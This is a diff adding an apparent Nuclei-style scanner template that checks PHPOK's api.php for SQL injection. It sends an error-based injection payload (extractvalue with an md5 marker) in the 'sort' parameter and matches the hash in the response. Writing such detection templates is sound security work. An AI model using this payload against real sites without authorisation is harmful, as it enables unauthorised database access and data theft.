@@ -1,0 +1,20 @@
+id: phpok-sqli
+info:
+    name: phpok-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://github.com/jinqi520
+    tags: xlens-seed,phpok-sqli
+variables:
+    r1: '{{rand_int(800000000,1000000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/api.php?c=project&f=index&token=1234&id=news&sort=1 and extractvalue(1,concat(0x7e,md5({{r1}}))) --+'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(substr(md5(to_string(r1)), 0, 31)))
